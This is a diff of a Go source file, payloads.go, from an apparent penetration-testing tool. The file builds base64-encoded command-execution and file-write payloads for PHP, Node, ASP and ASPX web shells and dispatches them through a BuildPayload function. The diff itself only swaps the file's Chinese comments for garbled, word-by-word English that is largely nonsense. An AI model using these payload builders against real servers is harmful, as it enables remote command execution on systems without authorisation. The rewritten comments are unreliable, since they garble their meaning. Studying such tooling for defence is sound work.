@@ -1,8 +1,8 @@
 package webshell
 
-// payloads.go — 各脚本语言的 payload 构造（移植自 AI-PENTEST webshell/payloads.py）。
-// 协议：参数全部 base64 后填入模板（@CMD@/@CWD@/@PATH@/@CONTENT@ 等占位符），
-// 服务端 eval 后输出以 __WS_CWD__ / __WS_END__ / __WS_PONG__ 标记包裹。
+// payloads.go — eachscriptthislanguageof payload constructbuild（portself AI-PENTEST webshell/payloads.py）。
+// protocol：parameterall base64 afterfillentertemplate（@CMD@/@CWD@/@PATH@/@CONTENT@ etcoccupybit符），
+// serviceend eval afteroutputby __WS_CWD__ / __WS_END__ / __WS_PONG__ markpackage裹。
 
 import (
 	"encoding/base64"
@@ -18,7 +18,7 @@ const (
 
 func b64s(s string) string { return base64.StdEncoding.EncodeToString([]byte(s)) }
 
-// build 填充模板占位符。值为空时对应占位符替换为空串。
+// build filltemplateoccupybit符。valueisemptywhenforshouldoccupybit符replaceswitchisemptystring。
 func build(tpl string, kv ...string) string {
 	if len(kv)%2 != 0 {
 		panic("build: odd kv")
@@ -300,7 +300,7 @@ try {
 process.stdout.write("`+EndMarker+`");`, "@PATH@", b64s(path), "@CONTENT@", b64s(content))
 }
 
-// ---------- ASP / ASPX（受限：exec 为主） ----------
+// ---------- ASP / ASPX（receivelimit：exec ismain） ----------
 
 func aspExec(cmd string) string {
 	return build(`Dim cmdB64, xml, node, cmd
@@ -321,7 +321,7 @@ Response.Write exec.StdErr.ReadAll()
 Response.Write "`+EndMarker+`"`, "@CMD@", b64s(cmd))
 }
 
-// aspxExec ASPX shell 内部直接 Process.Start(cmd /c body)，body 就是命令本身。
+// aspxExec ASPX shell insidedepartmentdirect Process.Start(cmd /c body)，body theniscommandthisbody。
 func aspxExec(cmd, cwd string) string {
 	if cwd != "" {
 		return fmt.Sprintf("cd /d %q && %s", cwd, cmd)
@@ -329,9 +329,9 @@ func aspxExec(cmd, cwd string) string {
 	return cmd
 }
 
-// ---------- 分发 ----------
+// ---------- dividesend ----------
 
-// SupportedOps 返回脚本类型支持的操作列表（form-cmd/asp/aspx 仅有 exec）。
+// SupportedOps returnscriptthistypesupportofoperationcolumntable（form-cmd/asp/aspx onlyhave exec）。
 func SupportedOps(scriptType string) []string {
 	switch scriptType {
 	case "php":
@@ -348,7 +348,7 @@ func SupportedOps(scriptType string) []string {
 	return nil
 }
 
-// BuildPayload 构造一次调用的 payload 代码。
+// BuildPayload constructbuildonesecondarycallof payload code。
 func BuildPayload(scriptType, op string, params P) (string, error) {
 	switch scriptType {
 	case "php":
@@ -425,10 +425,10 @@ func BuildPayload(scriptType, op string, params P) (string, error) {
 			return aspxExec(params.Cmd, params.Cwd), nil
 		}
 	}
-	return "", fmt.Errorf("%s 不支持操作 %s（支持: %v）", scriptType, op, SupportedOps(scriptType))
+	return "", fmt.Errorf("%s notsupportoperation %s（support: %v）", scriptType, op, SupportedOps(scriptType))
 }
 
-// P payload 参数集合。
+// P payload parametercollectmerge。
 type P struct {
 	Cmd     string
 	Cwd     string
